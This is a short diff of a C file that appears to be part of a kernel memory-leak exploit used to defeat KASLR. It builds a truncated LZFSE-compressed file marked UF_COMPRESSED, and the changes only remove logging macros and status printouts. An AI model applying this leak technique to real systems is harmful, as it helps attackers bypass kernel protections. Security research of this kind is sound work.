@@ -28,12 +28,6 @@
 #include <sys/xattr.h>
 #include <unistd.h>
 
-#include "kaslr_log.h"
-
-#define printf(...) kslide_logf(0, __VA_ARGS__)
-#define fprintf(stream, ...) kslide_logf((stream) == stderr, __VA_ARGS__)
-#define perror(label) kslide_log_perror(label)
-
 #define PLAIN 698u /* bytes the "bvxn" block really holds */
 #define CUT 22u    /* bytes dropped from the end of the stream */
 #define MAXMISS 64 /* consecutive failed reads that mean it is fixed */
@@ -66,10 +60,6 @@ int leak_setup(const char* writableDirectory) {
         return 2;
     }
     slen -= CUT;
-    printf(
-        "[1] LZFSE stream: one \"bvxn\" block for %u bytes, last %u bytes "
-        "dropped -> %zu bytes\n",
-        PLAIN, CUT, slen);
 
     /* [2] */
     memcpy(x, &magic, 4);
@@ -98,7 +88,6 @@ int leak_setup(const char* writableDirectory) {
         leak_teardown();
         return 2;
     }
-    printf("[2] %s: uncompressed_size=%u, type 11, UF_COMPRESSED, mapped shared\n", path, TerminusLeakSize);
     miss = 0;
     return 0;
 }
